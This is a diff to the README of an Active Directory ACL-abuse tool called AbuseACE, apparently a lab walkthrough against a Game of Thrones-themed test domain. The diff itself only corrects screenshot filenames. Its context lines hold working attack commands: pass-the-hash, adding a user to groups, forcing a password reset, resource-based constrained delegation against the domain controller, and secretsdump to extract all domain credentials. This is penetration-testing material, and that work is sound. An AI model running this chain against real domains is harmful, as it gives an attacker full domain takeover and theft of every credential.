@@ -118,7 +118,7 @@ python3 AbuseACE.py GenericAll -e u2u -c 'sam:Tarly123' -t maester --tool bloody
 
 Analyzing with BloodHound find controlled user `lord.varys` is a member of `Small Council` group and this group holds `AddMember` over `Dragonstone` group.
 
-![](screenshots/01_BH_AddMember.png.png)
+![](screenshots/01_BH_AddMember.png)
 
 Specify ACE and fill commands with **AbuseACE**
 
@@ -126,7 +126,7 @@ Specify ACE and fill commands with **AbuseACE**
 python3 AbuseACE.py AddMember -e u2g -c 'lord.varys:aad3b435b51404eeaad3b435b51404ee:52ff2a79823d81d6a3f4f8261d7acc59' -H -t Dragonstone --dc 192.168.56.10 -d sevenkingdoms.local
 ```
 
-![](screenshots/02_AA_AddMember.png.png)
+![](screenshots/02_AA_AddMember.png)
 
 Using `bloodyAD`
 
@@ -134,13 +134,13 @@ Using `bloodyAD`
 bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u lord.varys -p ':52ff2a79823d81d6a3f4f8261d7acc59' add groupMember
 ```
 
-![](screenshots/03_BA_AddMember.png.png)
+![](screenshots/03_BA_AddMember.png)
 
 Abused controlled user membership on `Small Council` holding `AddMember` ACE over `Dragonstone` to add itself to affected group. Now `lord.varys` adquires any privilege `Drangonstone` group holds.
 
 ##### WriteOwner over group
 
-![](screenshots/04_BH_WriteOwner.png.png)
+![](screenshots/04_BH_WriteOwner.png)
 
 `Dragonstone` group holds `WriteOwner` ACE over `Kingsguard` group
 
@@ -150,7 +150,7 @@ Specify ACE and fill commands with **AbuseACE**
 python3 AbuseACE.py WriteOwner -e u2g -c 'lord.varys:aad3b435b51404eeaad3b435b51404ee:52ff2a79823d81d6a3f4f8261d7acc59' -H -t Kingsguard --dc 192.168.56.10 -d sevenkingdoms.local
 ```
 
-![](screenshots/05_AA_WriteOwner.png.png)
+![](screenshots/05_AA_WriteOwner.png)
 
 Using `bloodyAD` escalation and abuse
 
@@ -172,13 +172,13 @@ bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u lord.varys -p ':52ff2a79
 bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u lord.varys -p ':52ff2a79823d81d6a3f4f8261d7acc59' add groupMember 'Kingsguard' 'lord.varys'
 ```
 
-![](screenshots/06_BA_WriteOwner.png.png)
+![](screenshots/06_BA_WriteOwner.png)
 
 Now `lord.varys` adquires any privilege `Kingsguard` group holds.
 
 ##### GenericAll over user
 
-![](screenshots/07_BH_GenericAll.png.png)
+![](screenshots/07_BH_GenericAll.png)
 
 `Kingsguard` group holds GenericAll ACE over `stannis.baratheon` user
 
@@ -188,7 +188,7 @@ Specify ACE and fill commands with **AbuseACE**
 python3 AbuseACE.py GenericAll -e u2u -c 'lord.varys:aad3b435b51404eeaad3b435b51404ee:52ff2a79823d81d6a3f4f8261d7acc59' -H -t stannis.baratheon --dc 192.168.56.10 -d sevenkingdoms.local
 ```
 
-![](screenshots/08_AA_GenericAll.png.png)
+![](screenshots/08_AA_GenericAll.png)
 
 Will do the most straight forward, reset target user's password. Using `bloodyAD`
 
@@ -196,17 +196,17 @@ Will do the most straight forward, reset target user's password. Using `bloodyAD
 bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u lord.varys -p ':52ff2a79823d81d6a3f4f8261d7acc59' set password 'stannis.baratheon' 'Newp@ssw0rd!'
 ```
 
-![](screenshots/09_BA_GenericAll.png.png)
+![](screenshots/09_BA_GenericAll.png)
 
 Password changed
 
-![](screenshots/10_nxc_GenericAll.png.png)
+![](screenshots/10_nxc_GenericAll.png)
 
 Target user `stannis.baratheon` is now controlled
 
 ##### GenericAll over computer account
 
-![](screenshots/11_BH_GenericAll_comp.png.png)
+![](screenshots/11_BH_GenericAll_comp.png)
 
 `stannis.baratheon` holds GenericAll ACE over `KINGSLANDING$` computer account, the Domain Controller in this domain.
 
@@ -216,7 +216,7 @@ Specify ACE and fill commands with **AbuseACE**
 python3 AbuseACE.py GenericAll -e u2c -c 'lord.varys:aad3b435b51404eeaad3b435b51404ee:52ff2a79823d81d6a3f4f8261d7acc59' -H -t 'KINGSLANDING$' --dc 192.168.56.10 -d sevenkingdoms.local --dc-host kingslanding.sevenkingdoms.local
 ```
 
-![](screenshots/12_AA_GenericAll_comp.png.png)
+![](screenshots/12_AA_GenericAll_comp.png)
 
 Abusing with RBCD
 
@@ -249,7 +249,7 @@ export KRB5CCNAME=Administrator@cifs_KINGSLANDING.sevenkingdoms.local@SEVENKINGD
 secretsdump.py -k -no-pass KINGSLANDING.sevenkingdoms.local
 ```
 
-![](screenshots/13_imp_GenericAll_comp.png.png)
+![](screenshots/13_imp_GenericAll_comp.png)
 
 Disclosed all domain credentials, `administrator` (DA), `krbtgt` keys, etc.
 
